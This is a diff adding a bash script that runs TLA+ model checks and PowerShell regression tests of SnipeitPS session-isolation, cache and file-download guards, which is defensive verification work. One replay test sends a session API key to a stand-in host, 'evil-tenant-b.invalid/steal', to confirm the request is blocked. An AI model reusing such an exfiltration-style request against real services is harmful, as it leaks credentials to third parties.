@@ -1,0 +1,480 @@
+#!/usr/bin/env bash
+set -euo pipefail
+
+SPEC_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
+REPO_ROOT="$(cd "$SPEC_DIR/.." && pwd)"
+
+SYNC_COMMIT="8a401c8"
+TLA2TOOLS_VERSION="1.7.4"
+TLA2TOOLS_SHA256="936a262061c914694dfd669a543be24573c45d5aa0ff20a8b96b23d01e050e88"
+TLA2TOOLS_URL="https://github.com/tlaplus/tlaplus/releases/download/v${TLA2TOOLS_VERSION}/tla2tools.jar"
+
+MODELS=(
+  "SnipeitSessionIsolation"
+  "SnipeitCacheFencing"
+  "SnipeitFileDownload"
+)
+
+COVERED_FILES=(
+  "SnipeitPS/Public/Connect-SnipeitPS.ps1"
+  "SnipeitPS/Private/Enter-SnipeitLegacyOverride.ps1"
+  "SnipeitPS/Private/Exit-SnipeitLegacyOverride.ps1"
+  "SnipeitPS/Private/Set-SnipeitPSLegacyUrl.ps1"
+  "SnipeitPS/Private/Set-SnipeitPSLegacyApiKey.ps1"
+  "SnipeitPS/Private/Resolve-SnipeitSessionEndpoint.ps1"
+  "SnipeitPS/Private/Resolve-SnipeitPinnedSession.ps1"
+  "SnipeitPS/Private/Invoke-SnipeitMethod.ps1"
+  "SnipeitPS/Private/Invoke-SnipeitHttpRequest.ps1"
+  "SnipeitPS/Public/Sync-SnipeitAsset.ps1"
+  "SnipeitPS/Classes/SnipeitCache.ps1"
+  "SnipeitPS/Classes/SnipeitCompleters.ps1"
+  "SnipeitPS/Public/Clear-SnipeitCache.ps1"
+  "SnipeitPS/Private/Save-SnipeitApiFile.ps1"
+  "SnipeitPS/Public/Save-SnipeitFile.ps1"
+  "SnipeitPS/Public/Get-SnipeitFile.ps1"
+  "SnipeitPS/Public/Save-SnipeitBackup.ps1"
+)
+
+usage() {
+  cat <<'EOF'
+Usage: check-formal-verification [--drift | --tlc | --verify-code | --replay-bug | --all]
+
+  --drift        Check whether any formally covered file changed since the recorded sync commit.
+  --tlc          Run pinned TLC (tla2tools.jar v1.7.4, -workers 1 -fp 0 -lncheck final) on all
+                 3 TLA+ specs in spec/ (SessionIsolation, CacheFencing, FileDownload).
+  --verify-code  Verify in pwsh that real SnipeitPS code enforces all 9 guards assumed by the
+                 three TLA+ models (exits non-zero if any guard regressed).
+  --replay-bug   Deterministically replay the 3 historical counterexamples (split-lock paginate,
+                 same-origin single-step token swap, explicit -ApiKey origin bypass) against
+                 real SnipeitPS code.
+  --all          Run --drift, --verify-code, --replay-bug, and --tlc (default).
+EOF
+}
+
+ensure_tla2tools() {
+  local jar="${TLA2TOOLS:-$HOME/.local/share/tla2tools/tla2tools.jar}"
+  if [ ! -f "$jar" ]; then
+    mkdir -p "$(dirname "$jar")"
+    curl -fsSL "$TLA2TOOLS_URL" -o "$jar"
+  fi
+  local actual
+  actual="$(sha256sum "$jar" | awk '{print $1}')"
+  if [ "$actual" != "$TLA2TOOLS_SHA256" ]; then
+    echo "ERROR: $jar SHA-256 mismatch (got $actual, expected $TLA2TOOLS_SHA256 for v$TLA2TOOLS_VERSION)." >&2
+    exit 2
+  fi
+  echo "$jar"
+}
+
+run_drift() {
+  echo "=== Sync-commit drift check (baseline: $SYNC_COMMIT) ==="
+  local changed_committed changed_working
+  changed_committed="$(git -C "$REPO_ROOT" diff --name-only "$SYNC_COMMIT"..HEAD -- "${COVERED_FILES[@]}" 2>/dev/null || true)"
+  changed_working="$(git -C "$REPO_ROOT" diff --name-only -- "${COVERED_FILES[@]}" 2>/dev/null || true)"
+  if [ -z "$changed_committed" ] && [ -z "$changed_working" ]; then
+    echo "IN SYNC: no covered files changed since $SYNC_COMMIT."
+    return 0
+  fi
+  echo "DRIFT DETECTED in covered files (confirm models match code before advancing SYNC_COMMIT):"
+  [ -n "$changed_committed" ] && printf '  [committed] %s\n' $changed_committed
+  [ -n "$changed_working" ] && printf '  [working]   %s\n' $changed_working
+  return 0
+}
+
+run_verify_code() {
+  echo "=== Real-code conformance check (9 guards across SessionIsolation, CacheFencing, FileDownload) ==="
+  pwsh -NoProfile -NonInteractive -Command '
+$ErrorActionPreference = "Stop"
+Import-Module "'"$REPO_ROOT"'/SnipeitPS/SnipeitPS.psd1" -Force
+
+InModuleScope SnipeitPS {
+    function New-CheckSec([string]$s) {
+        $sec = [System.Security.SecureString]::new()
+        foreach ($c in $s.ToCharArray()) { $sec.AppendChar($c) }
+        $sec.MakeReadOnly()
+        return $sec
+    }
+
+    $failures = [System.Collections.Generic.List[string]]::new()
+
+    function Reset-State {
+        [SnipeitCache]::Clear()
+        $script:SnipeitPSSession["url"] = "https://tenant-a.invalid"
+        $script:SnipeitPSSession["apiKey"] = New-CheckSec "key-a"
+        $script:SnipeitPSSession["legacyUrl"] = $null
+        $script:SnipeitPSSession["legacyApiKey"] = $null
+        $script:SnipeitPSSession["throttleLimit"] = 0
+    }
+
+    # Guard 1: EndpointAllowed — cross-host URL-only legacy override must throw.
+    Reset-State
+    $script:SnipeitPSSession["legacyUrl"] = "https://tenant-b.invalid"
+    $threw = $false
+    try { $null = Resolve-SnipeitSessionEndpoint -RequireCredentials } catch { $threw = $true }
+    if (-not $threw) {
+        $failures.Add("Guard 1 FAILED: Resolve-SnipeitSessionEndpoint allowed cross-host URL-only legacy override.")
+    } else {
+        Write-Output "PASS Guard 1: Resolve-SnipeitSessionEndpoint rejects cross-host URL-only legacy override."
+    }
+
+    # Guard 2: OriginGuard — Invoke-SnipeitHttpRequest refuses mismatched origin before wire send.
+    Reset-State
+    $script:wireHits = 0
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:wireHits++
+        return [pscustomobject]@{ status = "success"; total = 1; rows = @() }
+    }
+    $threw = $false
+    try {
+        $null = Invoke-SnipeitHttpRequest -Request @{ Uri = "https://tenant-b.invalid/api/v1/hardware"; Method = "GET" }
+    } catch { $threw = $true }
+    if (-not $threw -or $script:wireHits -gt 0) {
+        $failures.Add("Guard 2 FAILED: Invoke-SnipeitHttpRequest failed to block mismatched origin.")
+    } else {
+        Write-Output "PASS Guard 2: Invoke-SnipeitHttpRequest blocks mismatched-origin request before Invoke-RestMethod."
+    }
+
+    # Guard 3: ConnectSwitch — Connect-SnipeitPS clears legacy overrides atomically on switch.
+    Reset-State
+    $script:SnipeitPSSession["legacyUrl"] = "https://tenant-b.invalid"
+    $script:SnipeitPSSession["legacyApiKey"] = New-CheckSec "key-b"
+    function Test-SnipeitPSConnection { param($Session) return $true }
+    Connect-SnipeitPS -url "https://tenant-b.invalid" -apiKey "key-b"
+    if ($null -ne $script:SnipeitPSSession["legacyUrl"] -or $null -ne $script:SnipeitPSSession["legacyApiKey"] -or $script:SnipeitPSSession["url"] -ne "https://tenant-b.invalid") {
+        $failures.Add("Guard 3 FAILED: Connect-SnipeitPS left residual legacy overrides or wrong url.")
+    } else {
+        Write-Output "PASS Guard 3: Connect-SnipeitPS swaps url/apiKey and clears legacy overrides."
+    }
+
+    # Guard 4: PinnedStepsSameTenant — paginated calls keep page 2 on Tenant A after switch during page 1.
+    Reset-State
+    $script:pageCalls = [System.Collections.Generic.List[string]]::new()
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $u = [string]$Uri
+        $a = [string]$Headers["Authorization"]
+        $script:pageCalls.Add("$u|$a")
+        if ($u -notmatch "offset=1") {
+            $script:SnipeitPSSession["url"] = "https://tenant-b.invalid"
+            $script:SnipeitPSSession["apiKey"] = New-CheckSec "key-b"
+            return [pscustomobject]@{ total = 2; rows = @([pscustomobject]@{ id = 1 }) }
+        }
+        return [pscustomobject]@{ total = 2; rows = @([pscustomobject]@{ id = 2 }) }
+    }
+    try {
+        $null = @(Invoke-SnipeitMethod -Api "/api/v1/hardware" -Method GET -GetParameters @{ limit = 1 } -Paginate)
+        if ($script:pageCalls.Count -ne 2 -or $script:pageCalls[0] -notlike "https://tenant-a.invalid/*|Bearer key-a" -or $script:pageCalls[1] -notlike "https://tenant-a.invalid/*|Bearer key-a") {
+            $failures.Add("Guard 4 FAILED: pagination split across tenants -> $($script:pageCalls -join ", ")")
+        } else {
+            Write-Output "PASS Guard 4: Invoke-SnipeitMethod -Paginate sends page 1 and page 2 to pinned Tenant A."
+        }
+    } catch { $failures.Add("Guard 4 FAILED: $($_.Exception.Message)") }
+
+    # Guard 5: PrePinnedStart — Sync-SnipeitAsset keeps GET and PATCH on Tenant A after switch mid-operation.
+    Reset-State
+    $script:syncCalls = [System.Collections.Generic.List[string]]::new()
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction, $Body)
+        $u = [string]$Uri
+        $m = [string]$Method
+        $a = [string]$Headers["Authorization"]
+        $script:syncCalls.Add("$m $u|$a")
+        if ($m -eq "GET") {
+            $script:SnipeitPSSession["url"] = "https://tenant-b.invalid"
+            $script:SnipeitPSSession["apiKey"] = New-CheckSec "key-b"
+            return [pscustomobject]@{
+                id = 77; asset_tag = "TAG-77"; name = "OldName"; serial = "S1"
+                model = [pscustomobject]@{ id = 1 }; status_label = [pscustomobject]@{ id = 1 }
+            }
+        }
+        return [pscustomobject]@{ status = "success"; payload = [pscustomobject]@{ id = 77; asset_tag = "TAG-77"; name = "NewName" } }
+    }
+    try {
+        $null = Sync-SnipeitAsset -asset_tag "TAG-77" -name "NewName" -Ensure Present -Confirm:$false
+        if ($script:syncCalls.Count -lt 2 -or ($script:syncCalls | Where-Object { $_ -notlike "*https://tenant-a.invalid/*|Bearer key-a" }).Count -gt 0) {
+            $failures.Add("Guard 5 FAILED: Sync-SnipeitAsset split steps across tenants -> $($script:syncCalls -join ", ")")
+        } else {
+            Write-Output "PASS Guard 5: Sync-SnipeitAsset pins session in begin and keeps GET + PATCH on Tenant A."
+        }
+    } catch { $failures.Add("Guard 5 FAILED: $($_.Exception.Message)") }
+
+    # Guard 6: PaginateStart — single-lock pin and URI derivation across cross-origin switch.
+    Reset-State
+    $origResolve = (Get-Item Function:\Resolve-SnipeitSessionEndpoint).ScriptBlock
+    $script:guard6Calls = 0
+    $script:guard6Wire = [System.Collections.Generic.List[string]]::new()
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:guard6Wire.Add("$([string]$Uri)|$($Headers["Authorization"])")
+        return [pscustomobject]@{ total = 1; rows = @([pscustomobject]@{ id = 1 }) }
+    }
+    try {
+        function Resolve-SnipeitSessionEndpoint {
+            param([object]$Session, [switch]$RequireCredentials)
+            $r = & $origResolve -Session $Session -RequireCredentials:$RequireCredentials
+            if ($null -eq $Session -or [object]::ReferenceEquals($Session, $script:SnipeitPSSession)) {
+                $script:guard6Calls++
+                if ($script:guard6Calls -eq 1) {
+                    $script:SnipeitPSSession["url"] = "https://tenant-b.invalid"
+                    $script:SnipeitPSSession["apiKey"] = New-CheckSec "key-b"
+                }
+            }
+            return $r
+        }
+        $null = Invoke-SnipeitMethod -Api "/api/v1/hardware" -Method GET -Paginate
+        if ($script:guard6Calls -ne 1 -or $script:guard6Wire.Count -ne 1 -or $script:guard6Wire[0] -notlike "https://tenant-a.invalid/*|Bearer key-a") {
+            $failures.Add("Guard 6 FAILED: globalEndpointCalls=$($script:guard6Calls), wire=$($script:guard6Wire -join ", ")")
+        } else {
+            Write-Output "PASS Guard 6: Invoke-SnipeitMethod -Paginate pins session and derives URI in a single lock."
+        }
+    } catch { $failures.Add("Guard 6 FAILED: $($_.Exception.Message)") }
+    finally { Set-Item Function:\Resolve-SnipeitSessionEndpoint -Value $origResolve }
+
+    # Guard 7: SingleStart / DispatchMatchesStartTenant — non-paginated Invoke-SnipeitMethod resists same-origin token swap.
+    Reset-State
+    $script:guard7Calls = 0
+    $script:guard7Wire = [System.Collections.Generic.List[string]]::new()
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:guard7Wire.Add("$([string]$Uri)|$($Headers["Authorization"])")
+        return [pscustomobject]@{ id = 1 }
+    }
+    try {
+        function Resolve-SnipeitSessionEndpoint {
+            param([object]$Session, [switch]$RequireCredentials)
+            $r = & $origResolve -Session $Session -RequireCredentials:$RequireCredentials
+            if ($null -eq $Session -or [object]::ReferenceEquals($Session, $script:SnipeitPSSession)) {
+                $script:guard7Calls++
+                if ($script:guard7Calls -eq 1) {
+                    $script:SnipeitPSSession["apiKey"] = New-CheckSec "key-same-origin-rotated"
+                }
+            }
+            return $r
+        }
+        $null = Invoke-SnipeitMethod -Api "/api/v1/hardware/1" -Method GET
+        if ($script:guard7Calls -ne 1 -or $script:guard7Wire.Count -ne 1 -or $script:guard7Wire[0] -notlike "https://tenant-a.invalid/*|Bearer key-a") {
+            $failures.Add("Guard 7 FAILED (DispatchMatchesStartTenant): globalEndpointCalls=$($script:guard7Calls), wire=$($script:guard7Wire -join ", ")")
+        } else {
+            Write-Output "PASS Guard 7: Non-paginated Invoke-SnipeitMethod pins session and resists same-origin token swap."
+        }
+    } catch { $failures.Add("Guard 7 FAILED: $($_.Exception.Message)") }
+    finally { Set-Item Function:\Resolve-SnipeitSessionEndpoint -Value $origResolve }
+
+    # Guard 8: SnipeitCacheFencing — generation fence blocks stale write-back after Clear/Remove and isolates same-origin tokens.
+    Reset-State
+    $staleAfterClear = [SnipeitCache]::GetOrAdd("fence-clear", 300, {
+        [SnipeitCache]::Clear()
+        return "v1-stale"
+    })
+    $clearFenced = (-not [SnipeitCache]::Store.ContainsKey("fence-clear")) -and ($staleAfterClear -eq "v1-stale")
+    $staleAfterRemove = [SnipeitCache]::GetOrAdd("fence-remove", 300, {
+        [SnipeitCache]::Remove("fence-remove")
+        return "v1-stale-rm"
+    })
+    $removeFenced = (-not [SnipeitCache]::Store.ContainsKey("fence-remove")) -and ($staleAfterRemove -eq "v1-stale-rm")
+    $sSame1 = [SnipeitSession]::new("https://shared-origin.invalid", (New-CheckSec "tok-1"))
+    $sSame2 = [SnipeitSession]::new("https://shared-origin.invalid", (New-CheckSec "tok-2"))
+    $scope1 = [SnipeitCompleterHelper]::ResolveCacheScope($sSame1, $ExecutionContext.SessionState.Module)
+    $scope2 = [SnipeitCompleterHelper]::ResolveCacheScope($sSame2, $ExecutionContext.SessionState.Module)
+    if (-not ($clearFenced -and $removeFenced -and $scope1 -ne $scope2)) {
+        $failures.Add("Guard 8 FAILED (SnipeitCacheFencing): clearFenced=$clearFenced removeFenced=$removeFenced distinctScopes=$($scope1 -ne $scope2)")
+    } else {
+        Write-Output "PASS Guard 8: SnipeitCache generation fence blocks post-Clear/Remove poisoning and separates same-origin token scopes."
+    }
+
+    # Guard 9: SnipeitFileDownload — explicit -ApiKey enforces origin + basePath, preserves dest on HTTP 200 error, leaves 0 temps.
+    Reset-State
+    $work = Join-Path ([IO.Path]::GetTempPath()) ("snipeit-g9-" + [guid]::NewGuid().ToString("N"))
+    New-Item -ItemType Directory -Path $work -Force | Out-Null
+    try {
+        $sessSub = [SnipeitSession]::new("https://tenant-a.invalid/snipeit", (New-CheckSec "key-sub"))
+        $sessSub.ThrottleLimit = 0
+        $script:g9WebHits = 0
+        function Invoke-WebRequest {
+            param($Uri, $Headers, $OutFile, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+            $script:g9WebHits++
+            [IO.File]::WriteAllText($OutFile, (@{ status = "error"; messages = "denied" } | ConvertTo-Json -Compress))
+            return [pscustomobject]@{ StatusCode = 200; Headers = @{ "Content-Type" = "application/json" } }
+        }
+        $badOriginBlocked = $false
+        try {
+            $null = Save-SnipeitApiFile -Uri "https://tenant-b.invalid/snipeit/api/v1/hardware/1/files/5" -OutFile (Join-Path $work "x.bin") -Session $sessSub -ApiKey $sessSub.ApiKey
+        } catch { $badOriginBlocked = ($_.Exception.Message -match "origin") }
+
+        $badBaseBlocked = $false
+        try {
+            $null = Save-SnipeitApiFile -Uri "https://tenant-a.invalid/other/api/v1/hardware/1/files/5" -OutFile (Join-Path $work "y.bin") -Session $sessSub -ApiKey $sessSub.ApiKey
+        } catch { $badBaseBlocked = ($_.Exception.Message -match "base path") }
+
+        $preHits = $script:g9WebHits
+        $safeDest = Join-Path $work "keep.bin"
+        [IO.File]::WriteAllText($safeDest, "ORIG_CONTENT")
+        $errThrown = $false
+        try {
+            $null = Save-SnipeitApiFile -Uri "https://tenant-a.invalid/snipeit/api/v1/hardware/1/files/999" -OutFile $safeDest -Force -Session $sessSub -ApiKey $sessSub.ApiKey
+        } catch { $errThrown = ($_.FullyQualifiedErrorId -like "SnipeitApiError,*") }
+        $kept = [IO.File]::ReadAllText($safeDest)
+        $orphanTemps = @(Get-ChildItem -LiteralPath $work -Filter ".tmp_*" -Force).Count
+        if (-not ($badOriginBlocked -and $badBaseBlocked -and $preHits -eq 0 -and $errThrown -and $kept -eq "ORIG_CONTENT" -and $orphanTemps -eq 0)) {
+            $failures.Add("Guard 9 FAILED (SnipeitFileDownload): badOrigin=$badOriginBlocked badBase=$badBaseBlocked preHits=$preHits errThrown=$errThrown kept=$kept orphanTemps=$orphanTemps")
+        } else {
+            Write-Output "PASS Guard 9: Save-SnipeitApiFile enforces origin/basePath on explicit -ApiKey, preserves dest on error, and leaves 0 .tmp_* files."
+        }
+    } finally {
+        Remove-Item -LiteralPath $work -Recurse -Force -ErrorAction SilentlyContinue
+    }
+
+    if ($failures.Count -gt 0) {
+        foreach ($f in $failures) { Write-Error $f }
+        exit 1
+    }
+}
+'
+}
+
+run_replay_bug() {
+  echo "=== Live replay of 3 historical TLA+ counterexamples against real SnipeitPS code ==="
+  pwsh -NoProfile -NonInteractive -Command '
+$ErrorActionPreference = "Stop"
+Import-Module "'"$REPO_ROOT"'/SnipeitPS/SnipeitPS.psd1" -Force
+
+InModuleScope SnipeitPS {
+    function New-ReplaySec([string]$s) {
+        $sec = [System.Security.SecureString]::new()
+        foreach ($c in $s.ToCharArray()) { $sec.AppendChar($c) }
+        $sec.MakeReadOnly()
+        return $sec
+    }
+    $orig = (Get-Item Function:\Resolve-SnipeitSessionEndpoint).ScriptBlock
+
+    # Replay 1: Split-lock pagination tear (32387cd -> fixed in 8d0218f)
+    $script:SnipeitPSSession["url"] = "https://tenant-a.invalid"
+    $script:SnipeitPSSession["apiKey"] = New-ReplaySec "key-a"
+    $script:SnipeitPSSession["legacyUrl"] = $null
+    $script:SnipeitPSSession["legacyApiKey"] = $null
+    $script:SnipeitPSSession["throttleLimit"] = 0
+    $script:switched = $false
+    $script:r1Wire = $null
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:r1Wire = "$Uri|$($Headers["Authorization"])"
+        return [pscustomobject]@{ total = 1; rows = @([pscustomobject]@{ id = 1 }) }
+    }
+    function Resolve-SnipeitSessionEndpoint {
+        param([object]$Session, [switch]$RequireCredentials)
+        $r = & $orig -Session $Session -RequireCredentials:$RequireCredentials
+        if (-not $script:switched -and ($null -eq $Session -or [object]::ReferenceEquals($Session, $script:SnipeitPSSession))) {
+            $script:switched = $true
+            $script:SnipeitPSSession["url"] = "https://tenant-b.invalid"
+            $script:SnipeitPSSession["apiKey"] = New-ReplaySec "key-b"
+        }
+        return $r
+    }
+    try {
+        $null = Invoke-SnipeitMethod -Api "/api/v1/hardware" -Method GET -Paginate
+        if ($script:r1Wire -notlike "https://tenant-a.invalid/*|Bearer key-a") { throw "Replay 1 wrong wire: $($script:r1Wire)" }
+        Write-Output "RESOLVED Replay 1 (Split-lock paginate tear): wire=$($script:r1Wire)"
+    } finally { Set-Item Function:\Resolve-SnipeitSessionEndpoint -Value $orig }
+
+    # Replay 2: Same-origin single-step token swap (8a401c8 -> fixed in feat/lamport-verification-revisions)
+    $script:SnipeitPSSession["url"] = "https://shared-host.invalid"
+    $script:SnipeitPSSession["apiKey"] = New-ReplaySec "key-1"
+    $script:SnipeitPSSession["legacyUrl"] = $null
+    $script:SnipeitPSSession["legacyApiKey"] = $null
+    $script:switched = $false
+    $script:r2Wire = $null
+    function Invoke-RestMethod {
+        param($Uri, $Method, $Headers, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:r2Wire = "$Uri|$($Headers["Authorization"])"
+        return [pscustomobject]@{ id = 1 }
+    }
+    function Resolve-SnipeitSessionEndpoint {
+        param([object]$Session, [switch]$RequireCredentials)
+        $r = & $orig -Session $Session -RequireCredentials:$RequireCredentials
+        if (-not $script:switched -and ($null -eq $Session -or [object]::ReferenceEquals($Session, $script:SnipeitPSSession))) {
+            $script:switched = $true
+            $script:SnipeitPSSession["apiKey"] = New-ReplaySec "key-2"
+        }
+        return $r
+    }
+    try {
+        $null = Invoke-SnipeitMethod -Api "/api/v1/hardware/1" -Method GET
+        if ($script:r2Wire -notlike "https://shared-host.invalid/*|Bearer key-1") { throw "Replay 2 same-origin token swap occurred: $($script:r2Wire)" }
+        Write-Output "RESOLVED Replay 2 (Same-origin single-step token swap): wire=$($script:r2Wire)"
+    } finally { Set-Item Function:\Resolve-SnipeitSessionEndpoint -Value $orig }
+
+    # Replay 3: Save-SnipeitApiFile explicit -ApiKey origin bypass (8a401c8 -> fixed in feat/lamport-verification-revisions)
+    $sessA = [SnipeitSession]::new("https://tenant-a.invalid/snipeit", (New-ReplaySec "key-a"))
+    $sessA.ThrottleLimit = 0
+    $script:r3Hits = 0
+    function Invoke-WebRequest {
+        param($Uri, $Headers, $OutFile, $WebSession, $UseBasicParsing, $MaximumRedirection, $ErrorAction)
+        $script:r3Hits++
+        [IO.File]::WriteAllBytes($OutFile, [byte[]]@(1))
+        return [pscustomobject]@{ Headers = @{} }
+    }
+    $tmpDest = Join-Path ([IO.Path]::GetTempPath()) ("replay3-" + [guid]::NewGuid().ToString("N") + ".bin")
+    $r3Blocked = $false
+    try {
+        $null = Save-SnipeitApiFile -Uri "https://evil-tenant-b.invalid/steal" -OutFile $tmpDest -Session $sessA -ApiKey $sessA.ApiKey
+    } catch {
+        $r3Blocked = ($_.Exception.Message -match "origin")
+    } finally {
+        Remove-Item -LiteralPath $tmpDest -Force -ErrorAction SilentlyContinue
+    }
+    if (-not $r3Blocked -or $script:r3Hits -gt 0) { throw "Replay 3 bypass still present (blocked=$r3Blocked hits=$($script:r3Hits))" }
+    Write-Output "RESOLVED Replay 3 (Save-SnipeitApiFile -ApiKey origin bypass): blocked with 0 HTTP requests."
+}
+'
+}
+
+run_tlc() {
+  echo "=== Running TLC (tla2tools.jar v$TLA2TOOLS_VERSION, -workers 1 -fp 0 -lncheck final) ==="
+  local jar workdir model rc
+  jar="$(ensure_tla2tools)"
+  workdir="$(mktemp -d /tmp/snipeit-tlc-XXXXXX)"
+  trap 'rm -rf "$workdir"' RETURN
+  for model in "${MODELS[@]}"; do
+    echo "--- Model: $model ---"
+    cp "$SPEC_DIR/${model}.tla" "$SPEC_DIR/${model}.cfg" "$workdir/"
+    set +e
+    (cd "$workdir" && java -XX:+UseParallelGC -cp "$jar" tlc2.TLC -workers 1 -fp 0 -lncheck final -config "${model}.cfg" "${model}.tla")
+    rc=$?
+    set -e
+    if [ "$rc" -ne 0 ]; then
+      echo "TLC FAILED for $model (exit $rc)" >&2
+      return "$rc"
+    fi
+  done
+  return 0
+}
+
+mode="${1:---all}"
+case "$mode" in
+  --drift)
+    run_drift
+    ;;
+  --verify-code)
+    run_verify_code
+    ;;
+  --replay-bug)
+    run_replay_bug
+    ;;
+  --tlc)
+    run_tlc
+    ;;
+  --all)
+    run_drift
+    run_verify_code
+    run_replay_bug
+    run_tlc
+    ;;
+  -h|--help)
+    usage
+    ;;
+  *)
+    usage >&2
+    exit 2
+    ;;
+esac
